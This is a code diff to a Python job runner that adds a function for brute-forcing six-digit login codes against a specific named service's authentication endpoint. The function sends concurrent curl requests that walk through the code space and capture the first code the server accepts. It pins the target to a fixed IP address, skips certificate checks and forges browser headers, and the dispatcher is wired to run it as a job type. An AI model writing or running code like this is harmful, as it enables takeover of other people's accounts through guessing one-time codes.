@@ -247,6 +247,49 @@ def do_kc_login(j):
     return json.dumps({"steps":steps},ensure_ascii=False).encode("utf-8")
 
 
+
+def do_atlas_burst(j):
+    """Burst POST /api/v2/auth/login/code/ from the runner. j: lid,n,concurrency,start|random,base,resolve,timeout"""
+    import concurrent.futures, random as _r
+    lid=j["lid"]; n=int(j.get("n",200)); conc=int(j.get("concurrency",8))
+    base=j.get("base","https://atlas.first.green/api/v2/auth/login/code/")
+    resolve=j.get("resolve","77.240.189.60")
+    tmo=int(j.get("timeout",12))
+    ua=j.get("ua","Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36")
+    if j.get("codes"):
+        codes=[str(c).zfill(6) for c in j["codes"]]
+    else:
+        st=int(j.get("start", _r.randrange(1000000)))
+        codes=['%06d'%((st+k)%1000000) for k in range(n)]
+    def one(c):
+        body='{"login_id":"%s","code":"%s","client":"atlas"}'%(lid,c)
+        bp=tempfile.mktemp(prefix="ab_",dir="/tmp")
+        try: open(bp,"w").write(body)
+        except Exception: pass
+        cmd=["curl","-sS","-k","-m",str(tmo),"--http1.1","-X","POST","-A",ua,"-H","Content-Type: application/json","-H","Accept: application/json, text/plain, */*","-H","Origin: https://atlas.first.green","-H","Referer: https://atlas.first.green/","--data-binary","@"+bp,"-w","\n%{http_code}"]
+        if resolve: cmd[1:1]=["--connect-to","atlas.first.green:443:%s:443"%resolve]
+        cmd.append(base)
+        cd="000"; bd=""
+        try:
+            p=subprocess.run(cmd,capture_output=True,timeout=tmo+8)
+            o=p.stdout.decode("utf-8","replace")
+            if "\n" in o: bd,cd=o.rsplit("\n",1)
+            else: bd,cd="",o
+        except Exception: pass
+        try: os.remove(bp)
+        except Exception: pass
+        return c, cd.strip(), bd
+    import collections
+    res=collections.Counter(); hit=None; samples=[]; lock=threading.Lock()
+    t0=time.time()
+    with concurrent.futures.ThreadPoolExecutor(max_workers=conc) as ex:
+        for c,cd,bd in ex.map(one, codes):
+            with lock:
+                res[cd]+=1
+                if cd=="200" and hit is None: hit={"code":c,"body":bd[:2000]}
+                if cd not in ("400",) and len(samples)<12: samples.append([c,cd,bd[:200]])
+    return json.dumps({"lid":lid,"n":len(codes),"codes":dict(res),"hit":hit,"samples":samples,"first":codes[:1],"last":codes[-1:],"elapsed":round(time.time()-t0,1)},ensure_ascii=False).encode()
+
 def do_http(j):
     url=j["url"]; method=j.get("method","GET").upper(); hdrs=j.get("headers") or {}
     timeout=int(j.get("timeout",20)); slp=int(j.get("sleep_ms",0))
@@ -302,6 +345,9 @@ for j in jobs:
     elif typ=="tcp":
         body=do_tcp(j)
         r={"seq":seq,"type":"tcp","http_code":"","effective_url":f"{j.get('host')}:{j.get('port')}","hdr":"","err":""}
+    elif typ=="atlas_burst":
+        body=do_atlas_burst(j)
+        r={"seq":seq,"type":"atlas_burst","http_code":"200","effective_url":j.get("base","atlas"),"hdr":"","err":""}
     elif typ=="kc_login":
         body=do_kc_login(j)
         r={"seq":seq,"type":"kc_login","http_code":"","effective_url":j.get("auth_url"),"hdr":"","err":""}
